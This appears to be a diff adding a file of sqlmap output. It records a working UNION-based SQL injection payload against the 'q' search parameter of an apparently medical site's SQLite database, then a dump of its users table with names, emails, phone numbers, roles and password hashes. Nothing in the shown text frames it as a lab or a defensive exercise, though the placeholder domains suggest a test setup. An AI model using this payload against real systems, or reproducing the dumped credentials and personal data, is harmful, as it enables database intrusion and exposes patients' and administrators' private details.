@@ -1,0 +1,20 @@
+sqlmap identified the following injection point(s) with a total of 31 HTTP(s) requests:
+---
+Parameter: q (GET)
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 5 columns
+    Payload: q=cardio' UNION ALL SELECT NULL,NULL,CHAR(113,106,107,112,113)||CHAR(122,84,113,117,102,66,111,84,72,101,104,106,81,122,120,102,67,101,83,106,85,121,76,70,85,73,78,85,120,72,99,86,121,85,102,67,72,90,68,83)||CHAR(113,98,106,112,113),NULL,NULL-- HpCc
+---
+back-end DBMS: SQLite
+Database: <current>
+Table: users
+[4 entries]
++----+-------------------------+------------------+---------+----------------------------------+----------+------------------+---------------------+
+| id | email                   | phone            | role    | password                         | username | full_name        | created_at          |
++----+-------------------------+------------------+---------+----------------------------------+----------+------------------+---------------------+
+| 1  | admin@nilecare.example  | +20 100 111 2233 | admin   | ce5dec5f7d5cda41bd625bd6a23bb9aa | admin    | Dr. Hala Mansour | 2026-12-03 05:41:29 |
+| 2  | omar.redwan@example.com | +20 100 000 0002 | patient | 03cd86a8d1aef2e28d9a6ca9161706c8 | omar     | Omar Redwan      | 2026-12-03 05:41:29 |
+| 3  | sara.hassan@example.com | +20 101 555 8899 | patient | 03cd86a8d1aef2e28d9a6ca9161706c8 | sara     | Sara Hassan      | 2026-12-03 05:41:29 |
+| 4  | mina.fawzy@example.com  | +20 106 442 1177 | patient | 03cd86a8d1aef2e28d9a6ca9161706c8 | mina     | Mina Fawzy       | 2026-12-03 05:41:29 |
++----+-------------------------+------------------+---------+----------------------------------+----------+------------------+---------------------+
+
